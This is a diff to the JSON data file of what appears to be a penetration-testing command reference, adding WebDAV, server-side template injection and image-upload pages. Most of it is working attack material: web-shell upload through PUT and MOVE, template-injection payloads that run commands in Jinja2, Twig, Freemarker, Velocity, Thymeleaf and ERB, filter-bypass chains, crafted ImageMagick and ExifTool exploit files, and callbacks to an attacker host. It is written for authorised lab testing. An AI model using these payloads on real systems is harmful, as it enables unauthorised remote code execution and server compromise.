@@ -14973,6 +14973,348 @@
    "commandCount": 7
   },
   {
+   "slug": "webdav",
+   "title": "WebDAV — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🗂️",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 190,
+   "reviewed": "2026-12-11",
+   "tags": [
+    "webdav"
+   ],
+   "description": "WebDAV turns an HTTP server into a writable file share. When IIS or Apache enables it without restricting methods, an authenticated or anonymous client can `PUT` files into the web root and then request them — which is what turns \"file upload\" into code execution. Confirm the extension mapping before you spend time on a payload.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "webdav-detect-webdav",
+     "title": "Detect WebDAV",
+     "rawTitle": "Detect WebDAV",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "webdav-01",
+       "n": "01",
+       "title": "Confirm the DAV methods",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p <TARGET_PORT> --script http-webdav-scan <TARGET_IP>\ncurl -sS -i -X OPTIONS \"http://<TARGET_IP>:<TARGET_PORT>/\" | grep -iE \"^(Allow|DAV|Server):\"\ncurl -sS -i -X OPTIONS \"http://<TARGET_IP>:<TARGET_PORT>/<SUBDIR>\" | grep -iE \"^(Allow|DAV):\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`DAV: 1,2` and an `Allow` list containing `PUT`, `MOVE`, `COPY`, `MKCOL`, `PROPFIND` or `DELETE`.",
+        "decision": "`PUT` or `MOVE` allowed → Step 02. Only `PROPFIND`/`OPTIONS` → read-only DAV; use it for file discovery rather than upload. No DAV headers → this is plain HTTP; move to the upload page instead.",
+        "next": "Step 02.",
+        "mistake": "assuming `OPTIONS` lists every method. Some servers restrict methods per path; repeat the check on each directory you care about.",
+        "evidence": "the `OPTIONS` response with the `Allow` and `DAV` headers."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "webdav",
+       "tags": [
+        "webdav"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "webdav-02",
+       "n": "02",
+       "title": "Enumerate the collection",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X PROPFIND -H \"Depth: 1\" \"http://<TARGET_IP>:<TARGET_PORT>/\" | head -80\ncadaver \"http://<TARGET_IP>:<TARGET_PORT>/\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "file names, timestamps, authors and directories returned by `PROPFIND`, and a `cadaver` prompt that accepts `ls`.",
+        "decision": "writable directories and interesting files → Step 03. Authentication prompt → try the credentials you already hold before treating it as locked.",
+        "next": "Step 03.",
+        "mistake": "using a browser for `PROPFIND`. Browsers send `GET`; the listing only appears with an explicit `PROPFIND` and a `Depth` header.",
+        "evidence": "the `PROPFIND` listing and any credentials that worked."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "webdav",
+       "tags": [
+        "webdav"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "webdav-03",
+       "n": "03",
+       "title": "Test the upload path",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "davtest -url \"http://<TARGET_IP>:<TARGET_PORT>/\" -auth '<USERNAME>:<PASSWORD>'"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS -X PUT \"http://<TARGET_IP>:<TARGET_PORT>/canary-<RANDOM>.txt\" --data-binary \"webdav-canary\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/canary-<RANDOM>.txt\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`SUCCEED` lines from `davtest`, a `201 Created` on `PUT`, and the canary content on `GET`.",
+        "decision": "plain text uploads and reads back → find which extensions execute (Step 04). Upload is blocked → try `MOVE`/`COPY` (Step 05) or stop and use the application's own upload feature.",
+        "next": "Step 04.",
+        "mistake": "uploading a shell before confirming that a harmless file survives. If the server rewrites or quarantines uploads, no payload will work.",
+        "evidence": "the `PUT` status, the `GET` response, and the stored path."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "webdav",
+       "tags": [
+        "webdav"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "webdav-04",
+       "n": "04",
+       "title": "Find the executed extension",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "for ext in asp aspx php jsp phtml ashx asmx cer; do\n  curl -sS -o /dev/null -w \"$ext %{http_code}\\n\" -X PUT \\\n    \"http://<TARGET_IP>:<TARGET_PORT>/probe-<RANDOM>.$ext\" --data-binary \"probe\"\ndone"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS -i \"http://<TARGET_IP>:<TARGET_PORT>/probe-<RANDOM>.aspx\" | head -20"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `201` on upload and a response that runs the file rather than serving it as text (an error page from the runtime is a good sign).",
+        "decision": "an extension executes → Step 05. All extensions return the source as text → the server maps no handler in that directory, or an `.htaccess`/`web.config` is required.",
+        "next": "Step 05.",
+        "mistake": "assuming IIS means `.aspx` works everywhere. Request filtering and handler mappings are per-site; test rather than guess.",
+        "evidence": "the extension matrix with status codes, and the response that proves execution."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "webdav",
+       "tags": [
+        "webdav"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "webdav-05",
+       "n": "05",
+       "title": "Upload and trigger a payload",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X PUT \"http://<TARGET_IP>:<TARGET_PORT>/cmd.aspx\" --data-binary @cmd.aspx\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/cmd.aspx?cmd=whoami\""
+        },
+        {
+         "lang": "bash",
+         "code": "# when PUT is filtered, try COPY/MOVE into an executable directory\ncurl -sS -X MOVE \"http://<TARGET_IP>:<TARGET_PORT>/upload.txt\" \\\n  -H \"Destination: http://<TARGET_IP>:<TARGET_PORT>/cmd.aspx\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "command output from the requested URL, or a runtime error that shows the handler loaded your file.",
+        "decision": "output returns → RCE; capture it and clean up the file. The handler rejects the payload → request filtering is blocking tokens; use a minimal file and encode the parameter names.",
+        "next": "evidence capture and cleanup.",
+        "mistake": "leaving the shell on the target. Delete it with `DELETE` (or `cadaver rm`) and record that you did.",
+        "evidence": "the upload request, the URL that executed, the command output and the deletion."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "webdav",
+       "tags": [
+        "webdav"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "webdav-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "`PUT` allowed anonymously",
+         "Upload canary (Step 03)",
+         "Assume execution"
+        ],
+        [
+         "`DAV` but no `PUT`",
+         "`PROPFIND` enumeration (Step 02)",
+         "Force an upload"
+        ],
+        [
+         "Auth prompt",
+         "Try known credentials",
+         "Brute force first"
+        ],
+        [
+         "Text uploads work",
+         "Extension matrix (Step 04)",
+         "Upload a full shell blind"
+        ],
+        [
+         "`PUT` blocked, `MOVE` allowed",
+         "Move into web root (Step 05)",
+         "Give up"
+        ],
+        [
+         "No handler executes",
+         "Look for `.config`/`.htaccess` write",
+         "Claim RCE from an uploaded file"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "webdav-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`405 Method Not Allowed`",
+         "DAV disabled or method blocked",
+         "Re-check `OPTIONS`; try another path"
+        ],
+        [
+         "`401` on `PUT`",
+         "Auth required",
+         "Use the credentials you hold"
+        ],
+        [
+         "`403` after upload",
+         "Request filtering",
+         "Try a different extension or a benign payload"
+        ],
+        [
+         "File returns as text",
+         "No handler mapped",
+         "Use an executable directory"
+        ],
+        [
+         "`PROPFIND` returns empty",
+         "Wrong `Depth` or path",
+         "Set `Depth: 1`, try the site root"
+        ],
+        [
+         "Shell deleted immediately",
+         "Antivirus on the web root",
+         "Use a different path or stop"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "webdav-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The `OPTIONS` response proving DAV and the allowed methods.",
+        "The upload request, status code and storage path.",
+        "The extension that executed and the command output.",
+        "The deletion of every file you uploaded."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "webdav-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man curl`, `nmap --script-help http-webdav-scan`, `davtest -h`.",
+        "OWASP WSTG — testing for WebDAV:",
+        "Microsoft: WebDAV and request filtering on IIS."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "webdav-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `nmap` and `davtest` help output. No target was contacted, so every step is **Documented**. Method permissions and handler mappings are environment dependent; Steps 04–05 are **Conditional** and only run on an authorised lab."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 5,
+   "commandCount": 8
+  },
+  {
    "id": "4011e51238b581649211c0c5db9c94f8",
    "slug": "http",
    "title": "HTTP & HTTPS — Complete Command Reference",
@@ -17336,6 +17678,429 @@
    "commandCount": 6
   },
   {
+   "slug": "ssti",
+   "title": "Server-Side Template Injection — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🧬",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 55,
+   "reviewed": "2026-12-11",
+   "tags": [
+    "ssti"
+   ],
+   "description": "server-side template injection happens when user input is concatenated into a template before it is rendered. The engine evaluates your text as code, so `{{7*7}}` becomes `49` and a class walker becomes a shell. The work is proving evaluation, naming the engine, then using the shortest engine-specific path to command execution.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "ssti-detect-template-injection",
+     "title": "Detect template injection",
+     "rawTitle": "Detect template injection",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ssti-01",
+       "n": "01",
+       "title": "Send arithmetic probes",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7B7*7%7D%7D\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%24%7B7*7%7D\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%3C%25%3D%207*7%20%25%3E\"\ncurl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -d '{\"name\":\"{{7*7}}\"}'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`49` where the literal `{{7*7}}` should have been echoed, in a field name, an email template, a filename, a PDF title or an error page.",
+        "decision": "`49` appears → the input reaches a template engine; go to Step 02. The literal text appears → try a different sink before giving up. An error page appears → read the engine name from it and confirm in Step 02.",
+        "next": "Step 02.",
+        "mistake": "testing only the visible query parameter. Header values, JSON fields, filenames, order notes and support-ticket bodies are often rendered later by a template.",
+        "evidence": "the request, the response line with `49`, and the type of page that rendered it."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ssti-02",
+       "n": "02",
+       "title": "Name the engine",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "{{7*7}}      Jinja2, Twig, Nunjucks, Pebble  -> 49\n{{7*'7'}}    Jinja2 -> 7777777   unpatched Twig -> 49\n${7*7}       Freemarker, Velocity, JSP EL    -> 49\n*{7*7}       Thymeleaf (Spring)              -> 49\n<%= 7*7 %>   ERB, EJS, ASP                   -> 49\n#{7*7}       Ruby string interpolation       -> 49"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7B7*'7'%7D%7D\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7B7%2F0%7D%7D\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the multiplication identity (`7777777` means Jinja2), a traceback that names Twig, FreeMarker, Velocity, Thymeleaf or ERB, or an error that quotes a library.",
+        "decision": "Jinja2 → Step 04. Twig → Step 05. Anything Java or Ruby → Step 06. Still ambiguous → continue to Step 03 and use a payload that fails differently per engine.",
+        "next": "Step 03 if the engine is still unknown, otherwise Step 04, 05 or 06.",
+        "mistake": "treating `{{7*7}}` alone as proof of Jinja2. Twig, Nunjucks and Pebble answer the same way.",
+        "evidence": "the probe, the response, and the engine version from the error or the `Server`/`X-Powered-By` headers."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ssti-03",
+       "n": "03",
+       "title": "Confirm evaluation in non-reflected sinks",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/x-www-form-urlencoded\" \\\n  --data-urlencode \"name=canary{{7*7}}1337\"\ncurl -sS -H \"User-Agent: canary{{7*7}}1337\" \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?q={{7*7}}\" -o /tmp/ssti.html\ngrep -n \"canary.*49\\|49.*1337\" /tmp/ssti.html"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the evaluated value inside a generated document (PDF, invoice, report, email preview) or inside a value that is written to a file and read back later.",
+        "decision": "evaluation fires in a stored or generated artefact → that is the injection point to exploit, even if the live response looks clean. No sink evaluates → the first hit was client-side or a coincidence; re-test the input that produced it.",
+        "next": "Step 04, 05 or 06 for the engine named in Step 02.",
+        "mistake": "assuming the sink is the page you sent the request to. Grep the response body, generated files, mail headers and logs for the evaluated value.",
+        "evidence": "the input, the artefact, and the evaluated `49` inside it."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ssti-exploit-by-engine",
+     "title": "Exploit by engine",
+     "rawTitle": "Exploit by engine",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ssti-04",
+       "n": "04",
+       "title": "Jinja2 (Flask, Django-adjacent)",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "{{ config }}\n{{ config.__class__.__init__.__globals__['os'].popen('id').read() }}\n{{ cycler.__init__.__globals__.os.popen('id').read() }}\n{{ lipsum.__globals__[\"os\"].popen(\"id\").read() }}\n{{ ''.__class__.__mro__[1].__subclasses__() }}"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7Bcycler.__init__.__globals__.os.popen('id').read()%7D%7D\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`uid=33(www-data)` or equivalent in the response, or the full object graph from `subclasses()`.",
+        "decision": "`os` results → command execution; you can stop at Step 07 and record it. The payload is filtered → rebuild it with `|attr()` in Step 05, or move to Step 06 if the app is not Python.",
+        "next": "Step 07 (prove and record) once a command runs.",
+        "mistake": "assuming every `{{ }}` is Jinja2. A Django template will render the braces literally and the payload tells you nothing about Python.",
+        "evidence": "the payload, the command output, and the parameter that carried it."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ssti-05",
+       "n": "05",
+       "title": "Jinja2 with a filter in the way",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "{{ ''|attr('__class__')|attr('__mro__')|attr('__getitem__')(1)|attr('__subclasses__')() }}\n{{ request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')() }}"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the same object graph and command output, built without dots, underscores or quotes that the filter blocks.",
+        "decision": "the filtered variant returns output → the filter is bypassed; record the exact bypass. It is also blocked → enumerate the blocked token and try the `request.application` chain or a different global (`url_for`, `get_flashed_messages`).",
+        "next": "Step 07.",
+        "mistake": "sending a payload the WAF blocks over and over. Change the structure (attributes, indexing, string concatenation) instead of the command.",
+        "evidence": "the blocked payload, the bypass, and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ssti-06",
+       "n": "06",
+       "title": "Twig, Freemarker, Velocity, Thymeleaf or ERB",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "Twig 1.x   {{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}\nTwig 1.x   {{['id']|map('system')|join}}\nTwig 1.x   {{['id']|filter('system')}}\nFreemarker <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}\nVelocity   #set($x=$class.inspect(\"java.lang.Runtime\").type.getRuntime().exec(\"id\"))\nThymeleaf  *{T(java.lang.Runtime).getRuntime().exec('id')}\nERB        <%= system('id') %>   <%= `id` %>"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS --data-urlencode \"name=<#assign ex=\\\"freemarker.template.utility.Execute\\\"?new()>\\${ex(\\\"id\\\")}\" \\\n  \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "command output or an engine error that shows the class/utility was loaded.",
+        "decision": "output → Step 07. Sandbox or class-loader error → the engine is patched for that gadget; try the engine's sandbox escape or move to a different feature (report template, PDF export, email preview).",
+        "next": "Step 07.",
+        "mistake": "pasting a Twig payload into Freemarker. The engine named in Step 02 decides which syntax is legal.",
+        "evidence": "the engine, the payload, and the output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ssti-07",
+       "n": "07",
+       "title": "Prove execution and reach out-of-band",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# listener for blind injection\npython3 -m http.server <LOCAL_PORT>"
+        },
+        {
+         "lang": "text",
+         "code": "{{ cycler.__init__.__globals__.os.popen('curl http://<ATTACKER_IP>:<LOCAL_PORT>/ssti').read() }}\n<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"curl http://<ATTACKER_IP>:<LOCAL_PORT>/ssti\")}"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7Bcycler.__init__.__globals__.os.popen('id').read()%7D%7D\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the command output in the page, or a GET for `/ssti` in the listener log when the response is blank.",
+        "decision": "out-of-band hit → blind RCE confirmed; report it with the callback. No hit and no output → the payload may be evaluated in a sandboxed context; record the evaluated arithmetic from Step 01 as the finding and stop.",
+        "next": "evidence capture and cleanup.",
+        "mistake": "calling blind SSTI \"not exploitable\" because the page did not change. A callback proves the command ran.",
+        "evidence": "the payload, the command output or listener log, and the timestamp."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ssti",
+       "tags": [
+        "ssti"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ssti-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "`{{7*7}}` renders `49`",
+         "Name the engine (Step 02)",
+         "Report it as Jinja2 immediately"
+        ],
+        [
+         "`{{7*'7'}}` renders `7777777`",
+         "Jinja2 path (Step 04)",
+         "Continue guessing"
+        ],
+        [
+         "`${7*7}` renders `49`",
+         "Java/Ruby engines (Step 06)",
+         "Use Jinja2 syntax"
+        ],
+        [
+         "Evaluation only in a PDF or email",
+         "Treat the sink as the target",
+         "Test only the visible page"
+        ],
+        [
+         "Payload blocked by a filter",
+         "Rebuild with `attr()` (Step 05)",
+         "Resend the same payload"
+        ],
+        [
+         "Page never changes",
+         "Callback test (Step 07)",
+         "Declare it unexploitable"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ssti-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Braces render literally",
+         "Not a template sink, or auto-escaped",
+         "Try another sink (headers, filenames, stored fields)"
+        ],
+        [
+         "`49` but payload does nothing",
+         "Sandbox or restricted globals",
+         "Enumerate available globals; try the engine's documented escape"
+        ],
+        [
+         "Traceback leaks source paths",
+         "Debug mode on",
+         "Record it; it also names the engine"
+        ],
+        [
+         "WAF blocks `{{`",
+         "Signature filtering",
+         "Encode the braces, split the expression, or use `{%` blocks"
+        ],
+        [
+         "Callback never arrives",
+         "Egress filtering",
+         "Try DNS, or read the command output in the response"
+        ],
+        [
+         "Works once then errors",
+         "Template cached after first render",
+         "Reopen the feature or use a new session"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ssti-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The exact input and the parameter, header or file field that carried it.",
+        "The evaluated arithmetic and the engine fingerprint.",
+        "The command output, or the out-of-band callback with its timestamp.",
+        "Whether the sink was reflected, stored or generated into a document.",
+        "Cleanup of any stored payload or template change."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ssti-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "PortSwigger server-side template injection:",
+        "OWASP WSTG — testing for SSTI:",
+        "`man curl`."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ssti-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands and payloads were adapted from the private lotus-vault field notes and syntax-checked against the locally installed `curl` and `python3`. No target or template engine was contacted, so every step is **Documented**. Engine behaviour, sandboxing and filter rules are environment dependent; Steps 04–07 are **Conditional** and only run against an authorised lab."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 12
+  },
+  {
    "slug": "file-upload",
    "title": "File Upload — Complete Command Reference",
    "navTitle": "",
@@ -17570,6 +18335,88 @@
      "tables": []
     },
     {
+     "id": "file-upload-exploit-the-image-pipeline",
+     "title": "Exploit the image pipeline",
+     "rawTitle": "Exploit the image pipeline",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-upload-07",
+       "n": "07",
+       "title": "ImageMagick / ImageTragick",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# CVE-2016-3714: MVG with an embedded command\ncat > /tmp/tragick.mvg <<'EOF'\npush graphic-context\nviewbox 0 0 640 480\nfill 'url(https://<ATTACKER_IP>:<LOCAL_PORT>/x.png\"|id > /tmp/it.out\")'\npop graphic-context\nEOF\ncurl -sS -F \"file=@/tmp/tragick.mvg;type=image/png;filename=tragick.png\" \\\n  \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\""
+        },
+        {
+         "lang": "bash",
+         "code": "# confirm the callback or the command output, then check the processed response\npython3 -m http.server <LOCAL_PORT>\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" | head -20"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "an upload or image-processing feature that shells out to ImageMagick (`convert`, `mogrify`, thumbnail or PDF preview), and a callback listener you control.",
+        "lookFor": "a GET for `/x.png` in the listener log, or `uid=` inside a generated thumbnail, preview or PDF.",
+        "decision": "callback or output appears → the pipeline executes delegate commands; capture the version and use a reverse shell for interactive proof. No callback → the policy file may restrict delegates, or the file was never handed to ImageMagick; confirm the processor in the response headers and the error text first.",
+        "next": "prove impact with an interactive command, then evidence capture.",
+        "mistake": "uploading the MVG as `image/png` and assuming rejection means the bug is patched. Version and policy matter more than the MIME type; check `convert -version` on the target if you have a shell, or the `Server`/`X-Powered-By` headers from the response.",
+        "evidence": "the crafted file, the upload request, the callback with timestamp, and the processed artefact containing the output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-upload-08",
+       "n": "08",
+       "title": "ExifTool DjVu metadata",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# CVE-2021-22204: an annotation that ExifTool's DjVu parser evaluates as Perl\nprintf '(metadata\\n\"\\\\\\n\" . qx{id} . \\\\\\n\")\\n' > /tmp/anno.txt\ndjvumake /tmp/pwn.djvu INFO=1,1 BG=1 /tmp/anno.txt FORM:ANNO\nexiftool /tmp/pwn.djvu          # local sanity check: qx{id} runs on your own box\ncurl -sS -F \"file=@/tmp/pwn.djvu;filename=pwn.jpg\" \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\""
+        },
+        {
+         "lang": "bash",
+         "code": "# if djvumake is not installed, use the public PoC (Exploit-DB 49837) and swap in your command\nsearchsploit -p 49837"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "an upload path where metadata is read by an unpatched ExifTool (CVE-2021-22204), plus a listener.",
+        "lookFor": "the command firing when the server runs `exiftool` on the upload — a callback, a file written by the target user, or output in the response that renders metadata.",
+        "decision": "the command runs → the metadata parser is the execution path; note the ExifTool version and whether the app reads metadata on upload or on display. Nothing fires → ExifTool is patched (12.24+), or the upload path does not call it; move back to handler-based upload.",
+        "next": "evidence capture and cleanup of the crafted file.",
+        "mistake": "assuming every image upload reaches ExifTool. Local libraries (PIL, sharp) often strip metadata without invoking it; confirm which component reads the file before crafting the payload.",
+        "evidence": "the file, the trigger action, and the command result or callback timestamp."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "file-upload-decision-tree",
      "title": "Decision tree",
      "rawTitle": "Decision tree",
@@ -17611,6 +18458,11 @@
          "Execution works",
          "Prove `id`, then clean up (Step 06)",
          "Leave the shell online"
+        ],
+        [
+         "Images are processed server-side",
+         "ImageMagick / ExifTool path (Steps 07-08)",
+         "Assume the file is only stored"
         ]
        ]
       }
@@ -17706,14 +18558,14 @@
      "blocks": [
       {
        "type": "p",
-       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Step 06 is **Advanced** and leaves a file on the target."
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Steps 06–08 are **Conditional** — Step 06 leaves a file on the target, and Steps 07–08 only run against an authorised lab with a callback listener you control."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 6,
-   "commandCount": 6
